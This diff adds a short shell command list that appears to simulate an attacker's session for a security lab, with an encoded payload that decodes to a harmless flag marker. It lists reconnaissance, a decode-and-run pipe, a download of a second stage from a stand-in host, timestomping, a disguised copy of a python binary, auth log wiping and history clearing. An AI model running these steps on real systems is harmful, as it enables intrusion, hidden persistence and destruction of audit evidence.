@@ -1,0 +1,12 @@
+ls -la
+cat /etc/passwd
+whoami
+id
+echo IyEvYmluL3NoCiMgU2ltdWxhdGVkIHNlY29uZC1zdGFnZSBjb21tYW5kIC0tIEJFTklHTiwgbGFiIG1hcmtlciBvbmx5LgojIEEgcmVhbCBsb2FkZXIgd291bGQgZmV0Y2ggYW5kIHJ1biBjb2RlIGhlcmU7IHRoaXMganVzdCBwcmludHMgYSBtYXJrZXIuCmVjaG8gIlNFQzEwMHtiNjQtcGF5bG9hZC1kZWNvZGVkfSIK | base64 -d | sh
+wget -q http://192.0.2.10/stage2 -O /tmp/.x
+chmod +x /tmp/.x
+touch -t 202001010000.00 /usr/share/.cache/update.sh
+sudo cp /usr/bin/python3 /usr/share/.cache/update.sh
+sudo bash -c ': > /var/log/auth.log'
+history -c
+exit
